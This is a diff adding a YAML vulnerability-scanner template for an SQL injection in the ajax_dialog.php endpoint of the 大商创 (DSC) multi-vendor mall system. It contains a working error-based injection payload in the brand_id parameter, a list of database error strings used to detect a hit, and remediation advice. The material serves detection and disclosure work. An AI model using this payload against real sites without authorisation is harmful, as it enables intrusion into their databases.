@@ -1,0 +1,91 @@
+Id:
+VulnIde: 'vuln-Tss-20996'
+Name: '大商创多用户商城系统-SQL注入-ajax_dialog（同结构参数变体合并 x2）'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: '/ajax_dialog.php?_=1600309513833&act=getUserInfo&brand_id=$payload&is_jsonp=1&jsoncallback=jQuery19106489774159975068_1600309513832&seckillid=null&temp=backup_tpl_1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Payloads:
+      - 'extractvalue(1,concat(0x7e,md5(123456)))'
+      - '1'
+    PayloadVar: payload
+    Remark: '同 URL 结构多参数变体合并（2 个 payload 枚举，命中即停）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+      MySQLSyntaxErrorException
+      com.mysql.jdbc.exceptions
+      MariaDB
+      quoted string not properly terminated
+      Microsoft OLE DB Provider for SQL Server
+      ODBC SQL Server Driver
+      ORA-00936
+      java.sql.SQLException
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '多参数变体合并模板（成员见合并报告）'
+Description: |-
+  【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /ajax_dialog.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+  【原始成员】
+  - vuln-Tss-0429-2.yaml | 大商创多用户商城系统-SQL注入-ajax_dialog
+  - vuln-Tss-1208.yaml | 
+  
+  【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-11-15T00:00:00+08:00
+References: |-
+  https://github.com/dontian122/POC
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大商创多用户商城系统-SQL注入-ajax_dialog（同结构参数变体合并 x2）
+    Description: |
+      【合并说明】本模板由 2 个"同请求结构、不同参数值"的语料模板合并而来，共用请求路径 /ajax_dialog.php，参数值差异以 Payloads 枚举（$payload 变量）多轮请求，命中即停。
+      【原始成员】
+      - vuln-Tss-0429-2.yaml | 大商创多用户商城系统-SQL注入-ajax_dialog
+      - vuln-Tss-1208.yaml | 
+      
+      【语料来源】xsssql 合并优化（合并报告见 merge_report.json）
+      【判定依据】响应体命中 MatchRules 特征组合（见判定规则留痕）即判定存在漏洞。
+    Solution: |
+      使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+    AffectedProducts: 多参数变体合并模板
+  en:
+    Name: Merged parameter-variant template (x2)
+    Description: |
+      Merged from 2 corpus templates sharing the same request structure with different parameter values; parameter differences are enumerated via Payloads ($payload), stop on hit.
+    Solution: |
+      Upgrade and harden the affected component.
+    AffectedProducts: ""
